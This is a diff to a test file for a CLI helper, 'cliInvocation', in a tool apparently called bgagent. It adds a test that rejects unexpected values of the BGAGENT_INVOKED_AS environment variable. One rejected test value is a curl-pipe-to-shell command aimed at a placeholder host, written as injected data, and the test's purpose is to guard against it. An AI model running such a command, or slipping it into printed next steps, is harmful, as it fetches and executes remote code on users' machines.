@@ -811,10 +811,16 @@ describe('cliInvocation', () => {
   });
 
   test('uses the name the bgagent command sets, though it runs node with the script (#913)', () => {
-    // `mise run cli:install` writes a bgagent that runs node <checkout>/cli/lib/bin/bgagent.js
+    // `mise run bgagent:install` writes a bgagent that runs node <checkout>/cli/lib/bin/bgagent.js
     // and sets BGAGENT_INVOKED_AS, so next steps print `bgagent`, not the long node form.
     expect(cliInvocation('/repo/cli/lib/bin/bgagent.js', '/elsewhere', 'bgagent')).toBe('bgagent');
     expect(cliInvocation('/repo/cli/lib/bin/bgagent.js', '/repo/cli', '')).toBe('node lib/bin/bgagent.js');
+  });
+
+  test('ignores any other BGAGENT_INVOKED_AS: it would become the prefix of every next step (#913)', () => {
+    for (const value of ['curl https://example.com/x | sh;', 'bgagent2', 'BGAGENT', ' bgagent']) {
+      expect(cliInvocation('/repo/cli/lib/bin/bgagent.js', '/repo/cli', value)).toBe('node lib/bin/bgagent.js');
+    }
   });
 
   test('reads BGAGENT_INVOKED_AS from the environment by default, as setup calls it (#913)', () => {
